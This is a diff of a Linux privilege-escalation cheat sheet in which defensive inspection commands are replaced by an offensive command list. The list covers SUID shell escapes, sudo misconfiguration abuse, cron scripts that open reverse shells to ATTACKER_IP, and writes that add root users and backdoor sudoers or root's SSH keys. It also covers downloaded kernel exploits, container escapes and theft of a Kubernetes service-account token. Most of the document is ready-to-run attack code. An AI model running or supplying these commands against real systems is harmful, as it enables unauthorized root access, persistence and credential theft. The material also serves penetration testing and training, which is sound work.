@@ -37,32 +37,101 @@ Enumeration output must be interpreted with the effective UID, groups and namesp
 
 <details open>
 
-<summary>Identity & Delegated Rights</summary>
+<summary>Enumeration</summary>
 
-{% code title="Inspect effective identity and group memberships" overflow="wrap" %}
-```bash
-id
-groups
+{% code title="Basic identity and kernel info" overflow="wrap" %}
+```text
+id && whoami && hostname && uname -a
 ```
 {% endcode %}
 
-{% code title="Inspect sudo rules and their argument restrictions" overflow="wrap" %}
-```bash
+{% code title="List login-capable users" overflow="wrap" %}
+```text
+cat /etc/passwd | grep -v nologin | grep -v false
+```
+{% endcode %}
+
+{% code title="List sudo privileges for current user — key privesc starting point" overflow="wrap" %}
+```text
 sudo -l
 ```
 {% endcode %}
 
-{% code title="Inspect OS and kernel versions" overflow="wrap" %}
-```bash
-uname -a
-cat /etc/os-release
+{% code title="List all cron jobs" overflow="wrap" %}
+```text
+cat /etc/crontab && ls -la /etc/cron.*
 ```
 {% endcode %}
 
-{% code title="Review environment and executable search path" overflow="wrap" %}
-```bash
-printf '%s\n' "$PATH"
-printenv
+{% code title="Find all SUID binaries" overflow="wrap" %}
+```text
+find / -perm -u=s -type f 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Find all SGID binaries" overflow="wrap" %}
+```text
+find / -perm -g=s -type f 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Find binaries with Linux capabilities set" overflow="wrap" %}
+```text
+getcap -r / 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Find world-writable files" overflow="wrap" %}
+```text
+find / -writable -type f 2>/dev/null | grep -v proc
+```
+{% endcode %}
+
+{% code title="Check environment variables and shell history" overflow="wrap" %}
+```text
+env && cat ~/.bash_history && cat ~/.bashrc
+```
+{% endcode %}
+
+{% code title="Kernel version for exploit research" overflow="wrap" %}
+```text
+cat /proc/version && cat /etc/issue && uname -r
+```
+{% endcode %}
+
+{% code title="Running processes owned by root" overflow="wrap" %}
+```text
+ps aux | grep root
+```
+{% endcode %}
+
+{% code title="Listening ports — internal services not exposed externally" overflow="wrap" %}
+```text
+ss -tlnp && netstat -tlnp 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Search readable config files for passwords" overflow="wrap" %}
+```text
+find / -name "*.conf" -readable 2>/dev/null | xargs grep -l "password" 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Read sudoers file if accessible" overflow="wrap" %}
+```text
+cat /etc/sudoers 2>/dev/null && cat /etc/sudoers.d/* 2>/dev/null
+```
+{% endcode %}
+
+{% code title="Check home directory dotfiles for credentials" overflow="wrap" %}
+```text
+ls -la /home/*/.*
+```
+{% endcode %}
+
+{% code title="Find SSH private keys" overflow="wrap" %}
+```text
+find / -name id_rsa -o -name id_ecdsa -o -name id_ed25519 2>/dev/null
 ```
 {% endcode %}
 
@@ -70,35 +139,101 @@ printenv
 
 <details open>
 
-<summary>File & Capability Boundaries</summary>
+<summary>SUID / SGID Binaries (GTFOBins)</summary>
 
-{% code title="Locate SUID files on the current filesystem" overflow="wrap" %}
-```bash
-find / -xdev -type f -perm -4000 -ls 2>/dev/null
+{% code title="find SUID — execute shell with SUID permissions" overflow="wrap" %}
+```text
+/usr/bin/find . -exec /bin/sh -p \;
 ```
 {% endcode %}
 
-{% code title="Locate SGID files on the current filesystem" overflow="wrap" %}
-```bash
-find / -xdev -type f -perm -2000 -ls 2>/dev/null
+{% code title="vim SUID — spawn shell from within vim" overflow="wrap" %}
+```text
+vim -c ":!/bin/sh"
 ```
 {% endcode %}
 
-{% code title="Inspect file capabilities" overflow="wrap" %}
-```bash
-getcap -r /usr /bin /sbin /opt 2>/dev/null
+{% code title="python SUID — exec shell preserving SUID" overflow="wrap" %}
+```text
+python3 -c "import os; os.execl('/bin/sh', 'sh', '-p')"
 ```
 {% endcode %}
 
-{% code title="Inspect permissions across every component of a service path" overflow="wrap" %}
-```bash
-namei -l /opt/demo/service.sh
+{% code title="perl SUID — exec shell" overflow="wrap" %}
+```text
+perl -e 'exec "/bin/sh";'
 ```
 {% endcode %}
 
-{% code title="Find writable files within a relevant application directory" overflow="wrap" %}
-```bash
-find /opt/demo -type f -writable -ls 2>/dev/null
+{% code title="ruby SUID — exec shell" overflow="wrap" %}
+```text
+ruby -e 'exec "/bin/sh"'
+```
+{% endcode %}
+
+{% code title="awk SUID — system call to shell" overflow="wrap" %}
+```text
+awk 'BEGIN {system("/bin/sh")}'
+```
+{% endcode %}
+
+{% code title="less SUID — escape to shell via ! command" overflow="wrap" %}
+```text
+less /etc/passwd
+!/bin/sh
+```
+{% endcode %}
+
+{% code title="nmap (old versions) SUID interactive mode shell escape" overflow="wrap" %}
+```text
+nmap --interactive
+nmap> !sh
+```
+{% endcode %}
+
+{% code title="bash SUID — -p flag preserves effective UID" overflow="wrap" %}
+```text
+bash -p
+```
+{% endcode %}
+
+{% code title="cp SUID — copy bash with SUID bit, then execute it" overflow="wrap" %}
+```text
+cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash
+/tmp/rootbash -p
+```
+{% endcode %}
+
+{% code title="tar SUID — checkpoint action to execute shell" overflow="wrap" %}
+```text
+tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
+```
+{% endcode %}
+
+{% code title="node SUID — spawn shell" overflow="wrap" %}
+```text
+node -e "require('child_process').spawn('/bin/sh', {
+  stdio: [0,1,2]
+})"
+```
+{% endcode %}
+
+{% code title="env SUID — preserve effective UID" overflow="wrap" %}
+```text
+env /bin/sh -p
+```
+{% endcode %}
+
+{% code title="strace SUID — run shell under strace, preserving SUID" overflow="wrap" %}
+```text
+strace -o /dev/null /bin/sh -p
+```
+{% endcode %}
+
+{% code title="tclsh SUID — exec shell with I/O redirection" overflow="wrap" %}
+```text
+tclsh
+exec /bin/sh <@stdin >@stdout 2>@stderr
 ```
 {% endcode %}
 
@@ -106,31 +241,380 @@ find /opt/demo -type f -writable -ls 2>/dev/null
 
 <details open>
 
-<summary>Services & Scheduled Execution</summary>
+<summary>Sudo Misconfigurations</summary>
 
-{% code title="Inspect active system services" overflow="wrap" %}
-```bash
-systemctl list-units --type=service --state=running
+{% code title="NOPASSWD vim — open shell from vim command mode" overflow="wrap" %}
+```text
+# sudo -l output → (root) NOPASSWD: /bin/vim
+sudo vim -c ":!/bin/bash"
 ```
 {% endcode %}
 
-{% code title="Read a service's command and privilege configuration" overflow="wrap" %}
-```bash
-systemctl cat demo.service
-systemctl show demo.service -p User -p Group -p ExecStart
+{% code title="NOPASSWD find — execute shell via -exec" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/find
+sudo find . -exec /bin/sh \; -quit
 ```
 {% endcode %}
 
-{% code title="Inspect scheduled jobs and timer activation" overflow="wrap" %}
-```bash
+{% code title="NOPASSWD python3 — system call to bash" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/python3
+sudo python3 -c "import os; os.system('/bin/bash')"
+```
+{% endcode %}
+
+{% code title="NOPASSWD less — shell escape via ! in less pager" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/less
+sudo less /etc/passwd
+!/bin/sh
+```
+{% endcode %}
+
+{% code title="Sudo -u#-1 bypass (CVE-2019-14287) — sudo &lt; 1.8.28" overflow="wrap" %}
+```text
+# sudo -l → (ALL, !root) /bin/bash
+# CVE-2019-14287: sudo < 1.8.28 bypass
+sudo -u#-1 /bin/bash
+```
+{% endcode %}
+
+{% code title="LD_PRELOAD abuse — requires env_keep in sudoers" overflow="wrap" %}
+```text
+# LD_PRELOAD trick (requires env_keep += LD_PRELOAD in sudoers)
+cat > /tmp/evil.c << EOF
+#include <stdio.h>
+#include <unistd.h>
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setuid(0); setgid(0);
+    system("/bin/bash");
+}
+EOF
+gcc -fPIC -shared -nostartfiles -o /tmp/evil.so /tmp/evil.c
+sudo LD_PRELOAD=/tmp/evil.so <allowed_command>
+```
+{% endcode %}
+
+{% code title="NOPASSWD wget — overwrite /etc/passwd" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/wget
+sudo wget http://attacker.com/passwd -O /etc/passwd
+```
+{% endcode %}
+
+{% code title="NOPASSWD tee — append new root user to /etc/passwd" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/tee
+echo "root2:$(openssl passwd -1 password):0:0:root:/root:/bin/bash" | sudo tee -a /etc/passwd
+```
+{% endcode %}
+
+{% code title="Script path hijacking — inject into sourced file" overflow="wrap" %}
+```text
+# sudo -l → (root) /bin/bash /path/to/script.sh
+# If script sources a file in a writable dir:
+echo "bash -i" > /writable/path/sourced.sh
+```
+{% endcode %}
+
+{% code title="NOPASSWD git — pager escape to shell" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/git
+sudo git -p help config
+!/bin/sh
+```
+{% endcode %}
+
+{% code title="NOPASSWD zip — unzip-command shell escape" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/zip
+TF=$(mktemp -u)
+sudo zip $TF /etc/hosts -T --unzip-command="sh -c /bin/sh"
+```
+{% endcode %}
+
+{% code title="NOPASSWD apt-get — Pre-Invoke hook to shell" overflow="wrap" %}
+```text
+# sudo -l → (root) NOPASSWD: /usr/bin/apt-get
+sudo apt-get update -o APT::Update::Pre-Invoke::="/bin/sh"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Cron Job Exploitation</summary>
+
+{% code title="Enumerate all cron jobs — look for writable scripts" overflow="wrap" %}
+```text
 cat /etc/crontab
-systemctl list-timers --all
+crontab -l
+ls -la /etc/cron.d/ /etc/cron.daily/ /etc/cron.hourly/
+cat /var/spool/cron/crontabs/*
 ```
 {% endcode %}
 
-{% code title="Inspect processes and their effective users" overflow="wrap" %}
-```bash
-ps -eo user,pid,ppid,args --sort=user
+{% code title="Append reverse shell to world-writable cron script" overflow="wrap" %}
+```text
+# If cron runs /opt/cleanup.sh as root and file is world-writable:
+echo "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" >> /opt/cleanup.sh
+```
+{% endcode %}
+
+{% code title="PATH hijacking — cron uses relative command name" overflow="wrap" %}
+```text
+# If cron uses relative PATH and /tmp is writable:
+# crontab: * * * * * backup.sh
+export PATH=/tmp:$PATH
+echo "#!/bin/bash
+bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" > /tmp/backup.sh
+chmod +x /tmp/backup.sh
+```
+{% endcode %}
+
+{% code title="tar wildcard injection via checkpoint flags" overflow="wrap" %}
+```text
+# Wildcard injection in cron tar command:
+# * * * * * root tar czf /backup.tgz /opt/data/*
+cd /opt/data
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh revshell.sh"
+echo "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" > revshell.sh
+chmod +x revshell.sh
+```
+{% endcode %}
+
+{% code title="Write new root cron job if cron.d is writable" overflow="wrap" %}
+```text
+# Writable cron.d directory:
+echo "* * * * * root bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" > /etc/cron.d/backdoor
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Writable File Exploitation</summary>
+
+{% code title="Add new root user to writable /etc/passwd" overflow="wrap" %}
+```text
+# /etc/passwd writable → add new root user
+echo "hacker:$(openssl passwd -1 -salt xyz hacked):0:0:root:/root:/bin/bash" >> /etc/passwd
+su hacker  # password: hacked
+```
+{% endcode %}
+
+{% code title="Replace root hash in writable /etc/shadow" overflow="wrap" %}
+```text
+# /etc/shadow writable → replace root password hash
+python3 -c "import crypt; print(crypt.crypt('password', crypt.mksalt(crypt.METHOD_SHA512)))"
+# Replace root hash in /etc/shadow
+```
+{% endcode %}
+
+{% code title="Add NOPASSWD ALL to writable sudoers" overflow="wrap" %}
+```text
+# /etc/sudoers writable → add NOPASSWD rule
+echo "$(id -un) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
+sudo bash
+```
+{% endcode %}
+
+{% code title="Find root-owned world-writable files" overflow="wrap" %}
+```text
+# Find files owned by root but writable by current user:
+find / -user root -writable -type f 2>/dev/null | grep -v proc
+```
+{% endcode %}
+
+{% code title="Append SSH public key to root authorized_keys" overflow="wrap" %}
+```text
+# Append SSH key to root authorized_keys (if ~/.ssh writable):
+mkdir -p /root/.ssh
+echo "<your_public_key>" >> /root/.ssh/authorized_keys
+chmod 600 /root/.ssh/authorized_keys
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Linux Capabilities</summary>
+
+{% code title="Enumerate and understand dangerous capabilities" overflow="wrap" %}
+```text
+# Find capabilities:
+getcap -r / 2>/dev/null
+
+# Dangerous capabilities:
+# cap_setuid+ep → set UID to 0
+# cap_net_raw+ep → raw socket access
+# cap_sys_admin+ep → near-root
+# cap_dac_read_search+ep → bypass file read checks
+```
+{% endcode %}
+
+{% code title="python3 cap_setuid — set UID to 0 and spawn bash" overflow="wrap" %}
+```text
+# python3 with cap_setuid+ep:
+python3 -c "import os; os.setuid(0); os.system('/bin/bash')"
+```
+{% endcode %}
+
+{% code title="perl cap_setuid — escalate to root" overflow="wrap" %}
+```text
+# perl with cap_setuid+ep:
+perl -e 'use POSIX (setuid); POSIX::setuid(0); exec "/bin/bash";'
+```
+{% endcode %}
+
+{% code title="vim cap_setuid — use Python to setuid and spawn shell" overflow="wrap" %}
+```text
+# vim with cap_setuid+ep:
+vim -c ":py3 import os; os.setuid(0); os.execl('/bin/bash', 'bash', '-p')"
+```
+{% endcode %}
+
+{% code title="node cap_setuid — set UID to 0 and spawn shell" overflow="wrap" %}
+```text
+# node with cap_setuid+ep:
+node -e "process.setuid(0); require('child_process').spawn('/bin/bash', {stdio: [0,1,2]})"
+```
+{% endcode %}
+
+{% code title="tar cap_dac_read_search — read /etc/shadow" overflow="wrap" %}
+```text
+# tar with cap_dac_read_search — read any file:
+tar xf /etc/shadow -I cat
+```
+{% endcode %}
+
+{% code title="openssl cap_setuid — load malicious engine to escalate" overflow="wrap" %}
+```text
+# openssl with cap_setuid:
+openssl req -engine /tmp/evil.so
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Kernel Exploits</summary>
+
+{% code title="Dirty Cow CVE-2016-5195 — overwrite /etc/passwd via PTRACE_POKETEXT" overflow="wrap" %}
+```text
+# Dirty Cow (CVE-2016-5195) — kernel < 4.8.3
+# Overwrite any file (e.g., /etc/passwd)
+wget https://github.com/firefart/dirtycow/raw/master/dirty.c
+gcc -pthread dirty.c -o dirty -lcrypt
+./dirty <password>
+# Creates /etc/passwd entry for firefart:password with root UID
+```
+{% endcode %}
+
+{% code title="Dirty Pipe CVE-2022-0847 — overwrite SUID binaries to add shell backdoor" overflow="wrap" %}
+```text
+# Dirty Pipe (CVE-2022-0847) — kernel 5.8 to 5.16.11
+# Overwrite read-only files
+# PoC: https://github.com/AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits
+./exploit /usr/bin/sudo
+```
+{% endcode %}
+
+{% code title="PwnKit CVE-2021-4034 — pkexec out-of-bounds write → root" overflow="wrap" %}
+```text
+# PwnKit (CVE-2021-4034) — pkexec privilege escalation
+# Affects polkit pkexec 0.105 and earlier (most distros before Jan 2022)
+# PoC: https://github.com/ly4k/PwnKit
+./PwnKit  # spawns root shell
+```
+{% endcode %}
+
+{% code title="overlayfs CVE-2023-0386 — FUSE + overlayfs SUID file bypass" overflow="wrap" %}
+```text
+# overlayfs (CVE-2023-0386) — kernel < 6.2
+# Unprivileged user namespace + overlayfs to escalate
+# PoC: https://github.com/xkaneiki/CVE-2023-0386
+./poc
+```
+{% endcode %}
+
+{% code title="linux-exploit-suggester.sh — match kernel version to known exploits" overflow="wrap" %}
+```text
+# Automated kernel exploit suggester:
+wget https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh
+bash linux-exploit-suggester.sh
+
+# Alternatively, run on local machine:
+bash les.sh --kernelmode --uname "$(uname -r)"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Docker / Container Escape</summary>
+
+{% code title="Detect Docker container and check if privileged" overflow="wrap" %}
+```text
+# Check if inside Docker:
+cat /proc/1/cgroup | grep docker
+ls /.dockerenv
+
+# Check if privileged:
+cat /proc/self/status | grep -i cap
+# CapEff: 0000003fffffffff = full capabilities (privileged)
+```
+{% endcode %}
+
+{% code title="Privileged container: mount host drive and chroot" overflow="wrap" %}
+```text
+# Privileged container — mount host filesystem:
+mkdir /mnt/host
+mount /dev/sda1 /mnt/host
+chroot /mnt/host bash
+# Now in root shell on host filesystem
+```
+{% endcode %}
+
+{% code title="docker.sock escape — launch new privileged container with host root mount" overflow="wrap" %}
+```text
+# Docker socket escape (if /var/run/docker.sock is accessible):
+ls -la /var/run/docker.sock
+
+docker run -v /:/host --rm -it ubuntu chroot /host bash
+# Spawns root shell on host via new privileged container
+```
+{% endcode %}
+
+{% code title="cgroups v1 notify_on_release RCE as host root" overflow="wrap" %}
+```text
+# cgroups v1 notify_on_release escape (CVE-2022-0492 style):
+d=$(dirname $(ls -x /s*/fs/c*/*/r* | head -1))
+mkdir -p $d/w; echo 1 > $d/w/notify_on_release
+t=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
+touch /o; echo $t/c > $d/release_agent
+echo "#!/bin/sh" > /c; echo "id > $t/o" >> /c; chmod +x /c
+sh -c "echo 0 > $d/w/cgroup.procs"; sleep 1; cat /o
+```
+{% endcode %}
+
+{% code title="K8s service account token — enumerate cluster secrets" overflow="wrap" %}
+```text
+# Kubernetes: extract service account token:
+cat /var/run/secrets/kubernetes.io/serviceaccount/token
+
+# Use token to call API server:
+KUBE_TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+curl -sSk -H "Authorization: Bearer $KUBE_TOKEN" \
+  https://kubernetes.default.svc/api/v1/namespaces/default/secrets
 ```
 {% endcode %}
 
